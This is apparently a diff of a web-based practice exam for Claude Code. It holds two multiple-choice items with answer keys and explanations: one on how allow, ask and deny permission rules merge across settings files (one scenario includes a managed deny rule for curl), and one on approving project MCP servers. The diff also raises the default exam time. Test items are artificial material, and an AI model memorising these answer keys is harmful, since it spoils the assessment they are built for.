+  "s": "At a river trust, a data analyst keeps being asked to approve npm run deploy in the monitoring repository, although she chose 'Yes, and don't ask again' the first time. Her ~/.claude/settings.json allows Bash(npm run *). The committed .claude/settings.json has an ask rule for Bash(npm run deploy). Her .claude/settings.local.json now allows Bash(npm run deploy). The managed settings deny Bash(curl *) and set no other permission keys. She asks why her approval has not stuck. Which explanation is correct?",
+  "o": [
+   "Her user file's broader allow ranks below the shared project file, so for this repository the project file overrides it",
+   "Her approval was saved to the wrong file; standing approvals belong in the committed project settings to take effect",
+   "The managed deny on curl locks the Bash tool, so allow rules from lower levels are no longer read for any command",
+   "Rules from every level merge and ask is checked before allow, so the committed ask prompts whatever she allows"
+  ],
+  "c": 3,
+  "e": "D is right: Claude Code combines the allow, ask and deny lists from every level and then checks deny first, ask second and allow last, whichever file each rule came from. The committed ask rule matches npm run deploy, so it prompts even though her local file, which ranks above the shared project file, holds a matching allow (as of December 2026, check docs.claude.com). Only a change to the team's ask rule removes the prompt. A applies the 'highest level wins' rule for single values to permission lists, which merge instead; her user allow is still in force and simply loses to the ask. B has the location backwards: that prompt saves an allow rule to .claude/settings.local.json by design, and moving it into the shared file would not beat the ask either. C confuses a deny with the managed-only key allowManagedPermissionRulesOnly; a deny on curl blocks curl and leaves her other rules in force."
+ },
+ {
+  "d": "Domain 7 · Developer enablement",
+  "s": "A marine survey company commits a project-scoped MCP server for its tide-gauge database in .mcp.json at the root of its analysis repository. Six of nine analysts see its tools, and the nightly claude -p job uses them without trouble. On the other three laptops /mcp shows the server as disabled, and all three analysts remember closing a prompt about project servers on their first day. The platform lead wants the definition kept in the one committed file so that every change to it is reviewed. What should the three analysts do?",
+  "o": [
+   "Run claude mcp reset-project-choices, restart Claude Code, and approve the server when the prompt appears again",
+   "Add the same server at user scope with claude mcp add --scope user, so it loads on their laptops in every project",
+   "Copy the server's entry under an mcpServers key in .claude/settings.json, where team settings are read at start-up",
+   "Set MCP_TIMEOUT to 60000 before starting Claude Code, so the server has a full minute to start on their laptops"
+  ],
+  "c": 0,
+  "e": "A is right: a server from .mcp.json needs a one-time approval from each developer in an interactive session, and a dismissed prompt leaves it disabled; resetting the project choices and restarting brings the prompt back (as of December 2026, check docs.claude.com). The -p job works because headless runs load project servers without asking, which is why only some laptops fail. B would get the tools onto those laptops, but it puts private copies of the definition in each analyst's ~/.claude.json, outside the reviewed file, so later changes would bypass review. C puts the entry where Claude Code never reads MCP servers: settings.json has no mcpServers key, and project servers belong in .mcp.json. D treats a disabled server as a slow one; a start-up timeout would show as a failed connection, and on every machine, not as a disabled server on three."
  }
 ];
 
-const EXAM_MINUTES = parseInt(new URLSearchParams(location.search).get("min")) || 60;
+const EXAM_MINUTES = parseInt(new URLSearchParams(location.search).get("min")) || 120;
 const LETTERS = ["A","B","C","D"];
 const GUIDE_BASE = "../../read.html?doc=ccar-p/domains/";
 const GUIDES = {
